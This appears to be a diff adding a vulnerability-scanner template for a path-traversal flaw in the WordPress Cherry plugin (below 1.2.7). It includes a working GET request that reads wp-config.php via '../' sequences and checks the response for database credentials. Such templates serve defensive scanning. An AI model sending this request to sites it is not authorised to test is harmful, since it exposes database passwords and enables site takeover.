@@ -1,0 +1,35 @@
+id: cherry-file-download
+name: Cherry Plugin < 1.2.7 - Arbitrary File Retrieval and File Upload
+author: 0x_Akoko
+severity: high
+description: WordPress plugin Cherry < 1.2.7 contains an unauthenticated file upload and download vulnerability, allowing attackers to upload and download arbitrary files. This could result in attacker uploading backdoor shell scripts or downloading the wp-config.php file.
+tags:
+- wordpress
+- wp-plugin
+- lfi
+- wpscan
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/90034817-dee7-40c9-80a2-1f1cd1d033ee
+- https://github.com/CherryFramework/cherry-plugin
+info:
+  cwe-id: CWE-23
+  cvss-score: 8.6
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-content/plugins/cherry-plugin/admin/import-export/download-content.php?file=../../../../../wp-config.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
